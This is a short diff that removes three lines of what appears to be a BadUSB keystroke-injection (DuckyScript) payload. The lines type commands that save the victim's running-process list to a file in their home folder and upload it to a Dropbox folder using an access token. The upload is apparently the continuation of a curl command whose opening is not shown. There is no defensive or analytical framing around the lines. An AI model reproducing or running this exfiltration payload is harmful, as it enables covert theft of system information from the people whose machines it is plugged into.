@@ -1,3 +1,0 @@
-STRING ps aux > process.txt
-STRING TXT_PATH="/home/$USER_NAME/process.txt"
-STRING --header "Authorization: Bearer $ACCESS_TOKEN" --header "Dropbox-API-Arg: {\"path\": \"$DROPBOX_FOLDER\",\"mode\": \"add\",\"autorename\": true,\"mute\": false}" --header "Content-Type: application/octet-stream" --data-binary "@$TXT_PATH"
